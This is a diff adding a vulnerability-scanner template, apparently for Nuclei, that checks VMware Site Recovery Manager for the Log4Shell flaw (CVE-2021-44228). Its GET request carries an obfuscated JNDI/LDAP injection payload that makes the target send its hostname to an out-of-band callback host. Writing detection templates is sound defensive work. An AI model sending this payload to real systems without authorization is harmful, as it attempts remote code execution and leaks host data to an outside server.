@@ -1,0 +1,40 @@
+id: vmware-siterecovery-log4j-rce
+info:
+  name: VMware Site Recovery Manager - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - jndi
+  - log4j
+  - rce
+  - oast
+  - vmware
+  - siterecovery
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/dr/authentication/oauth2/oauth2login?error=$%7Bjndi%3Aldap%3A%2F%2F$%7B%3A-{{rand1}}%7D$%7B%3A-{{rand2}}%7D.$%7BhostName%7D.uri.{{interactsh-url}}%7D'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <title>Error - Site Recovery</title>
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - vmware
